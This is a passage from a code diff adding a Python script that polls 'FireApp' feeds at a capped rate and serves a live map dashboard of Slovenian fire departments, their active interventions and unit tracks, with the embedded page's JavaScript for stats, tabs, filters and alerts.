+            L.circleMarker(p, {renderer:cv, radius:9, color:'#fbbf24', weight:2.5, fillColor:'#f59e0b', fillOpacity:0.85})
+              .bindTooltip(esc(it.dept)+' (zgodovina)', {direction:'top'}).addTo(histLayer);
+          }
+          setFollow(p); map.setView(p, 15);
+        }
+      };
+    });
+  }
+}
+
+function renderStats(){
+  if(!ST) return;
+  const s = ST.stats||{};
+  const activeIv = IVD.filter(isActiveIv).length;
+  const histIv = IVD.filter(isHistoryIv).length;
+  $('s_depts').textContent = s.departments ?? '–';
+  $('s_units').textContent = s.units ?? '–';
+  $('s_active').textContent = s.active_depts ?? '–';
+  $('s_iv').textContent = activeIv;
+  $('s_trk').textContent = s.tracks ?? '–';
+  $('b_u').textContent = s.departments ?? 0;
+  $('b_i').textContent = activeIv;
+  $('b_h').textContent = histIv;
+  $('chip_iv').classList.toggle('hot', activeIv > 0);
+  const pct = s.departments ? Math.min(100, Math.round((s.updated/s.departments)*100)) : 0;
+  $('pfill').style.width = pct + '%';
+  $('ptxt').textContent = 'osveženo ' + (s.updated||0) + ' / ' + (s.departments||0) + ' društev (' + pct + '%)';
+}
+
+function renderAll(){ renderStats(); renderMap(); renderList(); }
+
+async function poll(){
+  try{
+    const d = await fetch('/api/state', {cache:'no-store'}).then(r => r.json());
+    ST = d; IVD = d.interventions||[];
+    if(seenIvIds === null){
+      seenIvIds = new Set(IVD.map(x => String(x.id)));
+    }else{
+      for(const it of IVD){
+        const k = String(it.id);
+        if(!seenIvIds.has(k)){
+          seenIvIds.add(k);
+          showToast(it);
+          playAlertChime();
+          break;
+        }
+      }
+    }
+    $('connPill').classList.remove('err'); $('connTxt').textContent = 'Povezano';
+    renderAll();
+  }catch(e){
+    $('connPill').classList.add('err'); $('connTxt').textContent = 'Brez povezave';
+    $('ptxt').textContent = 'strežnik nedosegljiv';
+  }
+}
+
+function switchTab(t){
+  TAB = t;
+  histLayer.clearLayers();
+  $('tab_u').classList.toggle('on', t==='u');
+  $('tab_i').classList.toggle('on', t==='i');
+  $('tab_h').classList.toggle('on', t==='h');
+  $('uFilters').style.display = t==='u' ? 'flex' : 'none';
+  $('iFilters').style.display = (t==='i' || t==='h') ? 'flex' : 'none';
+  $('sortSel').style.display = t==='u' ? 'block' : 'none';
+  renderList();
+}
+
+/* Event Bindings */
+$('tab_u').onclick = () => switchTab('u');
+$('tab_i').onclick = () => switchTab('i');
+$('tab_h').onclick = () => switchTab('h');
+$('ivAgeSel').onchange = e => { ivMapMaxAge = parseInt(e.target.value, 10) || 3600; renderAll(); };
+$('q').oninput = () => renderList();
+$('qClear').onclick = () => { $('q').value=''; renderList(); $('q').focus(); };
+$('sortSel').onchange = e => { sortBy = e.target.value; renderList(); };
+$('btnSide').onclick = () => document.body.classList.toggle('side-collapsed');
+$('btnFit').onclick = () => { setFollow(null); fitSlovenia(); };
+$('btnActive').onclick = () => { setFollow(null); fitActiveUnits(); };
+$('btnSound').onclick = () => {
+  soundOn = !soundOn;
+  $('btnSound').classList.toggle('on', soundOn);
+  $('btnSound').textContent = soundOn ? '🔔 Zvok VKL' : '🔔 Zvok';
+};
+$('btnFs').onclick = () => {
+  if(!document.fullscreenElement) document.documentElement.requestFullscreen().catch(()=>{});
+  else document.exitFullscreen().catch(()=>{});
+};
+
+$('chip_units').onclick = () => {
+  switchTab('u'); uFilter='active';
+  document.querySelectorAll('#uFilters .pill').forEach(x => x.classList.toggle('on', x.dataset.uf==='active'));
+  renderList(); fitActiveUnits();
+};
+$('chip_iv').onclick = () => { switchTab('i'); };
+$('chip_trk').onclick = () => {
+  switchTab('u'); uFilter='tracks';
+  document.querySelectorAll('#uFilters .pill').forEach(x => x.classList.toggle('on', x.dataset.uf==='tracks'));
+  renderList();
+};
+
+document.addEventListener('keydown', e => {
+  if(e.key === '/' && document.activeElement !== $('q')){ e.preventDefault(); $('q').focus(); }
+  else if(e.key === 'Escape'){
+    if(document.activeElement === $('q')){ $('q').value=''; renderList(); $('q').blur(); }
+    else $('detail').classList.remove('open');
+  }
+});
+
+document.querySelectorAll('#uFilters .pill').forEach(p => {
+  p.onclick = () => {
+    document.querySelectorAll('#uFilters .pill').forEach(x => x.classList.remove('on'));
+    p.classList.add('on'); uFilter = p.dataset.uf; renderList();
+  };
+});
+document.querySelectorAll('#iFilters .pill').forEach(p => {
+  p.onclick = () => {
+    document.querySelectorAll('#iFilters .pill').forEach(x => x.classList.remove('on'));
+    p.classList.add('on'); iFilter = p.dataset.if; renderList();
+  };
+});
+document.querySelectorAll('.l-pill').forEach(p => {
+  p.onclick = () => {
+    const k = p.dataset.layer;
+    layersOn[k] = !layersOn[k];
+    p.classList.toggle('on', layersOn[k]);
+    renderMap();
+  };
+});
+document.querySelectorAll('.bm-btn').forEach(b => {
+  b.onclick = () => {
+    const k = b.dataset.bm;
+    if(!BASEMAPS[k]) return;
+    document.querySelectorAll('.bm-btn').forEach(x => x.classList.remove('on'));
+    b.classList.add('on');
+    map.removeLayer(activeBM);
+    activeBM = BASEMAPS[k].addTo(map);
+  };
+});
+
+setInterval(() => { $('clock').textContent = new Date().toLocaleTimeString('sl-SI', {hour12:false}); }, 1000);
+poll(); setInterval(poll, 4000);
+</script></body></html>"""
+
+def main():
+    ap = argparse.ArgumentParser(description="National live dashboard for FireApp feeds")
+    ap.add_argument("--list", default="", help="department CSV (drustvoID,name,monA); auto-finds depts_all.csv")
+    ap.add_argument("--depts", default="", help="comma-separated drustvoID filter")
+    ap.add_argument("--limit", type=int, default=0, help="only first N departments (lighter)")
+    ap.add_argument("--poll-workers", type=int, default=8, help="background poll concurrency (default 8)")
+    ap.add_argument("--rate", type=int, default=12, help="max upstream requests/second (default 12)")
+    ap.add_argument("--cycle", type=int, default=45, help="min seconds between refreshes of a department")
+    ap.add_argument("--ui-interval", type=int, default=4, help="dashboard refresh seconds")
+    import os
+    ap.add_argument("--port", type=int, default=int(os.environ.get("PORT", "8080")))
+    ap.add_argument("--host", default=os.environ.get("HOST", "0.0.0.0" if os.environ.get("PORT") else "127.0.0.1"))
+    ap.add_argument("--no-interventions", action="store_true")
+    ap.add_argument("--show-drills", action="store_true", help="include VAJA/TEST interventions")
+    args = ap.parse_args()
+
+    import os
+    path = args.list
+    if not path:
+        for c in ["depts_all.csv", "recon/depts_all.csv", os.path.join(os.path.dirname(__file__), "depts_all.csv")]:
+            if os.path.exists(c): path = c; break
+    depts = []
+    if path and os.path.exists(path):
+        with open(path, newline="", encoding="utf-8-sig") as f:
+            for r in csv.DictReader(f):
+                monA = (r.get("monA") or "").strip()
+                if monA:
+                    depts.append({"did": (r.get("drustvoID") or "").strip(),
+                                  "name": (r.get("name") or "").strip(), "monA": monA})
+    if not depts:
+        print("ERROR: department list not found (depts_all.csv)."); return
+    if args.depts:
+        want = set(x.strip() for x in args.depts.split(",") if x.strip())
+        depts = [d for d in depts if d["did"] in want]
+    if args.limit:
+        depts = depts[:args.limit]
+
+    global POLLER
+    POLLER = Poller(depts, workers=max(1, args.poll_workers), cycle=max(5, args.cycle), rate=max(1, args.rate))
+    POLLER.start()
+    IV_CFG["enabled"] = not args.no_interventions
+    IV_CFG["real_only"] = not args.show_drills
+    threading.Thread(target=iv_loop, daemon=True).start()
+
+    print("=" * 64)
+    print("National Live Dashboard:  http://%s:%d" % (args.host, args.port))
+    print("Departments: %d | poll workers: %d | rate cap: %d req/s | per-dept cycle: %ds" %
+          (len(depts), args.poll_workers, args.rate, args.cycle))
+    print("Interventions: %s | list: %s" % ("OFF" if args.no_interventions else ("REAL only" if not args.show_drills else "ALL"), path))
+    print("Estimated first full sweep: ~%ds (then continuous refresh)" % int(len(depts) / max(1, args.rate)))
+    print("Press Ctrl+C to stop.")
+    print("=" * 64)
+    srv = ThreadingHTTPServer((args.host, args.port), Handler)
+    try: srv.serve_forever()
+    except KeyboardInterrupt: print("\nstopped")
+
+if __name__ == "__main__":
+    main()
